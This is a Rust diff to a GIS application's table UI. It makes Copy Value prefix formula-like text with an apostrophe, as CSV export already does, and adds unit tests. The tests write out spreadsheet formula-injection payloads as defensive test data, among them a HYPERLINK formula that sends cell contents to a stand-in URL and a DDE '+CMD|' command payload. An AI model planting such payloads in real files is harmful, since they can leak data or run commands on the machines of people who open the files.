@@ -97,11 +97,13 @@ fn greyed(ui: &mut Ui, label: &str, why: &str) {
     menu_row(ui, "", label, "", false).on_disabled_hover_text(why);
 }
 
-/// A cell's value as Copy Value copies it: what the table shows, but a number in full, where the
-/// table rounds it to six decimals.
+/// A cell's value as Copy Value copies it: what the table shows, but a number in full (where the
+/// table rounds it to six decimals) and formula-like text prefixed with an apostrophe, as CSV
+/// export writes it.
 fn cell_text(value: ValueRef<'_>) -> String {
     match value {
         ValueRef::Float(number) => number.to_string(),
+        ValueRef::Text(text) if rustgis_engine::data::io::csv_needs_guard(text) => format!("'{text}"),
         shown => shown.to_string(),
     }
 }
@@ -281,13 +283,26 @@ fn layer_rows(app: &mut RustGisApp, ui: &mut Ui, view: ViewKey, row: usize) {
 mod tests {
     use super::*;
 
-    /// Copy Value copies a number in full, not rounded to the six decimals the table shows.
+    /// Copy Value copies a number in full, not rounded to the six decimals the table shows, and
+    /// guards formula-like text as CSV export does while leaving ordinary numbers unguarded.
     #[test]
     fn copy_value_keeps_a_numbers_decimals() {
         assert_eq!(cell_text(ValueRef::Float(1.234_567_89)), "1.23456789");
         assert_eq!(cell_text(ValueRef::Float(0.000_000_1)), "0.0000001");
+        assert_eq!(cell_text(ValueRef::Float(-0.000_000_1)), "-0.0000001");
         assert_eq!(cell_text(ValueRef::Float(42.0)), "42");
+        assert_eq!(cell_text(ValueRef::Int(-42)), "-42");
         assert_eq!(cell_text(ValueRef::Text("Alpha")), "Alpha");
+        assert_eq!(cell_text(ValueRef::Text("-42.5")), "-42.5");
+        assert_eq!(cell_text(ValueRef::Text("+3.25")), "+3.25");
+        assert_eq!(
+            cell_text(ValueRef::Text(r#"=HYPERLINK("https://example.com/?x="&A1,"Lake Baikal")"#)),
+            r#"'=HYPERLINK("https://example.com/?x="&A1,"Lake Baikal")"#
+        );
+        assert_eq!(cell_text(ValueRef::Text("-1+1")), "'-1+1");
+        assert_eq!(cell_text(ValueRef::Text("+CMD|' /C calc'!A0")), "'+CMD|' /C calc'!A0");
+        assert_eq!(cell_text(ValueRef::Text("@SUM(A1)")), "'@SUM(A1)");
+        assert_eq!(cell_text(ValueRef::Text("\t=1+1")), "'\t=1+1");
         assert_eq!(cell_text(ValueRef::Null), "<Null>");
     }
 }
